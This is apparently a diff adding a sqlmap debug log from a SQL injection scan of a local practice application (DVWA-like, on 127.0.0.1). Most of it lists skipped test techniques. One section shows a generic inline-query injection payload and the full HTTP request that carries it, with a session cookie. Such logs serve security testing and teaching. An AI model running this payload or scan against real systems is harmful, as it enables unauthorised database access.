+[09:47:47] [DEBUG] skipping test 'Virtuoso AND error-based - WHERE or HAVING clause' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'Virtuoso OR error-based - WHERE or HAVING clause' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'IBM DB2 AND error-based - WHERE or HAVING clause' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'IBM DB2 OR error-based - WHERE or HAVING clause' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'ClickHouse AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'ClickHouse OR error-based - WHERE, HAVING, ORDER BY or GROUP BY clause' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'ClickHouse AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (getSetting)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'H2 AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (CAST)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'H2 OR error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (CAST)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'Spanner AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'Spanner OR error-based - WHERE, HAVING, ORDER BY or GROUP BY clause' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'SQLite >= 3.9 AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (JSON path)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'SQLite >= 3.9 OR error-based - WHERE or HAVING clause (JSON path)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'Presto AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (PARSE_DATA_SIZE)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'Presto OR error-based - WHERE or HAVING clause (PARSE_DATA_SIZE)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'MySQL >= 5.1 error-based - PROCEDURE ANALYSE (EXTRACTVALUE)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'MySQL >= 5.5 error-based - Parameter replace (BIGINT UNSIGNED)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'MySQL >= 5.5 error-based - Parameter replace (EXP)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'MySQL >= 5.6 error-based - Parameter replace (GTID_SUBSET)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'MySQL >= 5.7.8 error-based - Parameter replace (JSON_KEYS)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'MySQL >= 5.0 error-based - Parameter replace (FLOOR)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'MySQL >= 5.1 error-based - Parameter replace (UPDATEXML)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'MySQL >= 5.1 error-based - Parameter replace (EXTRACTVALUE)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'PostgreSQL error-based - Parameter replace' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'PostgreSQL error-based - Parameter replace (GENERATE_SERIES)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'Microsoft SQL Server/Sybase error-based - Parameter replace' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'Microsoft SQL Server/Sybase error-based - Parameter replace (integer column)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'Oracle error-based - Parameter replace' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'Firebird error-based - Parameter replace' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'IBM DB2 error-based - Parameter replace' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'MySQL >= 5.5 error-based - ORDER BY, GROUP BY clause (BIGINT UNSIGNED)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'MySQL >= 5.5 error-based - ORDER BY, GROUP BY clause (EXP)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'MySQL >= 5.6 error-based - ORDER BY, GROUP BY clause (GTID_SUBSET)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'MySQL >= 5.7.8 error-based - ORDER BY, GROUP BY clause (JSON_KEYS)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'MySQL >= 5.0 error-based - ORDER BY, GROUP BY clause (FLOOR)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'MySQL >= 5.1 error-based - ORDER BY, GROUP BY clause (EXTRACTVALUE)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'MySQL >= 5.1 error-based - ORDER BY, GROUP BY clause (UPDATEXML)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'MySQL >= 4.1 error-based - ORDER BY, GROUP BY clause (FLOOR)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'PostgreSQL error-based - ORDER BY, GROUP BY clause' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'PostgreSQL error-based - ORDER BY, GROUP BY clause (GENERATE_SERIES)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'Microsoft SQL Server/Sybase error-based - ORDER BY clause' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'Oracle error-based - ORDER BY, GROUP BY clause' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'Firebird error-based - ORDER BY clause' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'IBM DB2 error-based - ORDER BY clause' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'Microsoft SQL Server error-based - Stacking (RAISERROR)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'Microsoft SQL Server/Sybase error-based - Stacking (EXEC)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [INFO] testing 'Generic inline queries'
+[09:47:47] [PAYLOAD] (SELECT CONCAT(CONCAT('qvvkq',(CASE WHEN (7693=7693) THEN '1' ELSE '0' END)),'qjzzq'))
+[09:47:47] [TRAFFIC OUT] HTTP request [#14]:
+GET /vulnerabilities/sqli/?id=%28SELECT%20CONCAT%28CONCAT%28%27qvvkq%27%2C%28CASE%20WHEN%20%287693%3D7693%29%20THEN%20%271%27%20ELSE%20%270%27%20END%29%29%2C%27qjzzq%27%29%29&Submit=Submit HTTP/1.1
+Cache-Control: no-cache
+Cookie: PHPSESSID=3sm5v6v40ijvtcid91hnqofmv5; security=impossible
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8081/vulnerabilities/sqli/
+Host: 127.0.0.1:8081
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:47:47] [DEBUG] skipping test 'MySQL inline queries' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'PostgreSQL inline queries' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'Microsoft SQL Server/Sybase inline queries' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'Oracle inline queries' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'SQLite inline queries' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'Firebird inline queries' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'ClickHouse inline queries' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'MySQL >= 5.0.12 stacked queries (comment)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'MySQL >= 5.0.12 stacked queries' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'MySQL >= 5.0.12 stacked queries (query SLEEP - comment)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'MySQL >= 5.0.12 stacked queries (query SLEEP)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'MySQL < 5.0.12 stacked queries (BENCHMARK - comment)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'MySQL < 5.0.12 stacked queries (BENCHMARK)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'PostgreSQL > 8.1 stacked queries (comment)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'PostgreSQL > 8.1 stacked queries' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'PostgreSQL stacked queries (heavy query - comment)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'PostgreSQL stacked queries (heavy query)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'PostgreSQL < 8.2 stacked queries (Glibc - comment)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'PostgreSQL < 8.2 stacked queries (Glibc)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'Microsoft SQL Server/Sybase stacked queries (comment)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'Microsoft SQL Server/Sybase stacked queries (DECLARE - comment)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'Microsoft SQL Server/Sybase stacked queries' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'Microsoft SQL Server/Sybase stacked queries (DECLARE)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'Oracle stacked queries (DBMS_PIPE.RECEIVE_MESSAGE - comment)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'Oracle stacked queries (DBMS_PIPE.RECEIVE_MESSAGE)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'Oracle stacked queries (heavy query - comment)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'Oracle stacked queries (heavy query)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'Oracle stacked queries (DBMS_LOCK.SLEEP - comment)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'Oracle stacked queries (DBMS_LOCK.SLEEP)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'Oracle stacked queries (USER_LOCK.SLEEP - comment)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'Oracle stacked queries (USER_LOCK.SLEEP)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'IBM DB2 stacked queries (heavy query - comment)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'IBM DB2 stacked queries (heavy query)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'SQLite > 2.0 stacked queries (heavy query - comment)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'SQLite > 2.0 stacked queries (heavy query)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'Firebird stacked queries (heavy query - comment)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'Firebird stacked queries (heavy query)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'SAP MaxDB stacked queries (heavy query - comment)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'SAP MaxDB stacked queries (heavy query)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'HSQLDB >= 1.7.2 stacked queries (heavy query - comment)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'HSQLDB >= 1.7.2 stacked queries (heavy query)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'HSQLDB >= 2.0 stacked queries (heavy query - comment)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'HSQLDB >= 2.0 stacked queries (heavy query)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'MySQL >= 5.0.12 AND time-based blind (query SLEEP)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'MySQL >= 5.0.12 OR time-based blind (query SLEEP)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'MySQL >= 5.0.12 AND time-based blind (SLEEP)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'MySQL >= 5.0.12 OR time-based blind (SLEEP)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'MySQL >= 5.0.12 AND time-based blind (SLEEP - comment)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'MySQL >= 5.0.12 OR time-based blind (SLEEP - comment)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'MySQL >= 5.0.12 AND time-based blind (query SLEEP - comment)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'MySQL >= 5.0.12 OR time-based blind (query SLEEP - comment)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'MySQL < 5.0.12 AND time-based blind (BENCHMARK)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'MySQL > 5.0.12 AND time-based blind (heavy query)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'MySQL < 5.0.12 OR time-based blind (BENCHMARK)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'MySQL > 5.0.12 OR time-based blind (heavy query)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'MySQL < 5.0.12 AND time-based blind (BENCHMARK - comment)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'MySQL > 5.0.12 AND time-based blind (heavy query - comment)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'MySQL < 5.0.12 OR time-based blind (BENCHMARK - comment)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'MySQL > 5.0.12 OR time-based blind (heavy query - comment)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'MySQL >= 5.0.12 RLIKE time-based blind' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'MySQL >= 5.0.12 RLIKE time-based blind (comment)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'MySQL >= 5.0.12 RLIKE time-based blind (query SLEEP)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'MySQL >= 5.0.12 RLIKE time-based blind (query SLEEP - comment)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'MySQL AND time-based blind (ELT)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'MySQL OR time-based blind (ELT)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'MySQL AND time-based blind (ELT - comment)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'MySQL OR time-based blind (ELT - comment)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'PostgreSQL > 8.1 AND time-based blind' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'PostgreSQL > 8.1 OR time-based blind' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'PostgreSQL > 8.1 AND time-based blind (comment)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'PostgreSQL > 8.1 OR time-based blind (comment)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'PostgreSQL AND time-based blind (heavy query)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'PostgreSQL OR time-based blind (heavy query)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'PostgreSQL AND time-based blind (heavy query - comment)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'PostgreSQL OR time-based blind (heavy query - comment)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'Microsoft SQL Server/Sybase time-based blind (IF)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'Microsoft SQL Server/Sybase time-based blind (IF - comment)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'Microsoft SQL Server/Sybase AND time-based blind (heavy query)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'Microsoft SQL Server/Sybase OR time-based blind (heavy query)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'Microsoft SQL Server/Sybase AND time-based blind (heavy query - comment)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'Microsoft SQL Server/Sybase OR time-based blind (heavy query - comment)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'Oracle AND time-based blind' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'Oracle OR time-based blind' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'Oracle AND time-based blind (comment)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'Oracle OR time-based blind (comment)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'Oracle AND time-based blind (heavy query)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'Oracle OR time-based blind (heavy query)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'Oracle AND time-based blind (heavy query - comment)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'Oracle OR time-based blind (heavy query - comment)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'IBM DB2 AND time-based blind (heavy query)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'IBM DB2 OR time-based blind (heavy query)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'IBM DB2 AND time-based blind (heavy query - comment)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'IBM DB2 OR time-based blind (heavy query - comment)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'SQLite > 2.0 AND time-based blind (heavy query)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'SQLite > 2.0 OR time-based blind (heavy query)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'SQLite > 2.0 AND time-based blind (heavy query - comment)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'SQLite > 2.0 OR time-based blind (heavy query - comment)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'CUBRID AND time-based blind (SLEEP)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'CUBRID OR time-based blind (SLEEP)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'Firebird >= 2.0 AND time-based blind (heavy query)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'Firebird >= 2.0 OR time-based blind (heavy query)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'Firebird >= 2.0 AND time-based blind (heavy query - comment)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'Firebird >= 2.0 OR time-based blind (heavy query - comment)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'SAP MaxDB AND time-based blind (heavy query)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'SAP MaxDB OR time-based blind (heavy query)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'SAP MaxDB AND time-based blind (heavy query - comment)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'SAP MaxDB OR time-based blind (heavy query - comment)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'HSQLDB >= 1.7.2 AND time-based blind (heavy query)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'HSQLDB >= 1.7.2 OR time-based blind (heavy query)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'HSQLDB >= 1.7.2 AND time-based blind (heavy query - comment)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'HSQLDB >= 1.7.2 OR time-based blind (heavy query - comment)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'HSQLDB > 2.0 AND time-based blind (heavy query)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'HSQLDB > 2.0 OR time-based blind (heavy query)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'HSQLDB > 2.0 AND time-based blind (heavy query - comment)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'HSQLDB > 2.0 OR time-based blind (heavy query - comment)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'Informix AND time-based blind (heavy query)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'Informix OR time-based blind (heavy query)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'Informix AND time-based blind (heavy query - comment)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'Informix OR time-based blind (heavy query - comment)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'ClickHouse AND time-based blind (sleepEachRow)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'ClickHouse OR time-based blind (sleepEachRow)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'ClickHouse AND time-based blind (heavy query)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'ClickHouse OR time-based blind (heavy query)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'MySQL >= 5.1 time-based blind (heavy query) - PROCEDURE ANALYSE (EXTRACTVALUE)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'MySQL >= 5.1 time-based blind (heavy query - comment) - PROCEDURE ANALYSE (EXTRACTVALUE)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'MySQL >= 5.0.12 time-based blind - Parameter replace' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'MySQL >= 5.0.12 time-based blind - Parameter replace (substraction)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'MySQL < 5.0.12 time-based blind - Parameter replace (BENCHMARK)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'MySQL > 5.0.12 time-based blind - Parameter replace (heavy query - comment)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'MySQL time-based blind - Parameter replace (bool)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'MySQL time-based blind - Parameter replace (ELT)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'MySQL time-based blind - Parameter replace (MAKE_SET)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'PostgreSQL > 8.1 time-based blind - Parameter replace' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'PostgreSQL time-based blind - Parameter replace (heavy query)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'Microsoft SQL Server/Sybase time-based blind - Parameter replace (heavy queries)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'Oracle time-based blind - Parameter replace (DBMS_SESSION.SLEEP)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
